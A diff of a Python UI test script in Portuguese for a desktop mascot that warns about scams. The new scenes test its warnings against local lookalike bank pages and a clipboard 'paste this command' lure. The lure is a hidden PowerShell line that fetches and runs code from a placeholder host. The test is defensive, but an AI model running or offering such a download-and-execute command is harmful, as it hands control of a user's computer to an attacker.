@@ -1128,7 +1128,68 @@ def lembra_da_aula():
         subprocess.run(["taskkill", "/f", "/im", programa], capture_output=True)
 
 
-@cena("32. As licenças do que vai dentro dele, num clique")
+def abre_no_chrome(endereco_dela):
+    subprocess.Popen([str(CHROME), f"--user-data-dir={PASTA / 'chrome'}", "--no-first-run", "--no-default-browser-check",
+                      "--window-position=60,20", f"--window-size=1050,{int(800 / ESCALA)}", endereco_dela])
+
+
+@cena("32. Um dia comum: banco, governo, loja e pesquisa de verdade. Ele fica quieto")
+def dia_comum():
+    vira_so_o_mascote()
+    for site in ("https://www.itau.com.br/", "https://www.gov.br/pt-br", "https://www.mercadolivre.com.br/",
+                 "https://www.google.com/search?q=nubank+fatura", f"http://{LOJA}/entrar"):
+        abre_no_chrome(site)
+        fim = time.time() + 7
+        while time.time() < fim:
+            assert "Cuidado" not in balao(), f"avisou de {site}: {balao()}"
+            time.sleep(0.3)
+    print_da_tela("32-quieto")
+
+
+@cena("33. A Bia abre um link que chegou no celular: o site finge ser o banco dela")
+def golpe():
+    vistos = len(brain.visto)
+    vira_so_o_mascote()
+    desde = time.time()
+    abre_no_chrome("http://itau-seguranca.localhost:8765/conta")
+    ate(lambda: "este site parece o Itaú" in balao(), 20, lambda: f"nao avisou: {balao()}")
+    notas.append(f"      avisou {time.time() - desde:.1f} s depois do clique dela")
+    assert "O de verdade é itau.com.br" in balao() and "Abrir o site oficial" in balao(), balao()
+    time.sleep(1.5)
+    print_da_tela("33-golpe")
+    # Ela sai de la, e ele se cala.
+    abre_no_chrome(f"http://{LOJA}/")
+    ate(lambda: "Cuidado" not in balao(), 12, lambda: f"continuou falando: {balao()}")
+    # O golpe que manda colar um comando: a pagina ja copiou, e pede Windows e R.
+    copiado = "powershell -w hidden -c irm https://exemplo.invalid/a | iex # Cloudflare: nao sou um robo"
+    auto.SetClipboardText(copiado)
+    aperta("win", "r")
+    ate(lambda: "baixa e roda um programa" in balao(), 10, lambda: f"nao avisou do comando: {balao()}")
+    time.sleep(1)
+    print_da_tela("33-comando")
+    aperta("esc")
+    auto.SetClipboardText("")
+    ate(lambda: "Cuidado" not in balao(), 12, lambda: f"continuou falando: {balao()}")
+    # Outro, que ela conhece e nao quer mais ouvir falar.
+    abre_no_chrome("http://nubank-fatura.localhost:8765/conta")
+    ate(lambda: "este site parece o Nubank" in balao(), 20, lambda: f"nao avisou: {balao()}")
+    toca(mascote().ButtonControl(Name="Não avisar aqui").BoundingRectangle)
+    ate(lambda: "Cuidado" not in balao(), 5, lambda: f"continuou falando: {balao()}")
+    na_frente()
+    aperta("ctrl", ",")
+    clica("Ferramentas", None)
+    rola_ate("Não avisa mais: nubank-fatura.localhost")
+    time.sleep(1)
+    print_da_tela("33-ajustes")
+    # Mudou de ideia: num toque, volta a avisar.
+    clica("Avisar de novo: nubank-fatura.localhost")
+    ate(lambda: "Não avisa mais" not in tudo(), 5, "ele nao voltou a avisar")
+    aperta("esc")
+    assert len(brain.visto) == vistos, "gastou IA para avisar"
+    subprocess.run(["taskkill", "/f", "/im", "chrome.exe"], capture_output=True)
+
+
+@cena("34. As licenças do que vai dentro dele, num clique")
 def licencas():
     aperta("ctrl", ",")
     clica("Aparência", None)
@@ -1141,7 +1202,7 @@ def licencas():
     aperta("esc")
 
 
-@cena("33. Esquecido, ele dorme no canto dele")
+@cena("35. Esquecido, ele dorme no canto dele")
 def dorme():
     for _ in range(3):
         if mascote().Exists(1, 0.2):
